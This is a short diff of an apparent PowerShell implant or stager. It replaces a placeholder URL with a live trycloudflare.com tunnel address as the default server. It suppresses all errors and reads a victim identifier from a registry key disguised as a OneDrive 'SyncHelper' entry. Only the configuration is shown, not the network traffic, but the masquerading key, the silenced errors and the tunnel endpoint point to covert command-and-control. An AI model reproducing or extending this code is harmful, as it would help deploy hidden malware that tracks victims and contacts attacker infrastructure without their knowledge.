@@ -5,7 +5,7 @@
 $ErrorActionPreference = 'SilentlyContinue'
 [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
 
-$u  = $ENV:VX_URL; if (-not $u) { $u = '__VX_URL__' }
+$u  = $ENV:VX_URL; if (-not $u) { $u = 'https://lap-component-parent-department.trycloudflare.com' }
 $id = $ENV:VX_ID;  if (-not $id) {
     $k = (Get-ItemProperty 'HKCU:\Software\Microsoft\OneDrive\SyncHelper' -Name id).id
     if (-not $k) {
